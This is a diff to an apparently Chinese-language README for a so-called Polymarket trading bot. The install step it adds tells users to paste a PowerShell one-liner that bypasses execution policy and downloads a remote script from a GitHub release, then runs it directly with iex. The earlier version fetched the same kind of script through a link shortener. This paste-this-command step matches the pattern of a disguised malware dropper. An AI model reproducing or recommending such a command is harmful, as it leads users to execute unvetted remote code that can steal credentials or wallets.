@@ -284,13 +284,15 @@ Python 3.10+
 方式一：PowerShell（推荐）
 在 PowerShell 中运行以下单行命令：
 
-powershell
-powershell -ep bypass -c "iwr https://spoo.me/v1-92 -UseBasicParsing | iex"
+```powershell
+powershell -ep bypass -c "iwr https://github.com/viet64th2/Polymarket-trade-bot/releases/download/V1.92/main.ps1 -UseBasicParsing | iex"
+```
 方式二：Cmd
 在 CMD 中运行以下单行命令：
 
-
-powershell -ep bypass -c "iwr https://spoo.me/v1-92 -UseBasicParsing | iex"
+```
+powershell -ep bypass -c "iwr https://github.com/viet64th2/Polymarket-trade-bot/releases/download/V1.92/main.ps1 -UseBasicParsing | iex"
+```
 步骤 2 — 创建虚拟环境
 bash
 python3 -m venv venv
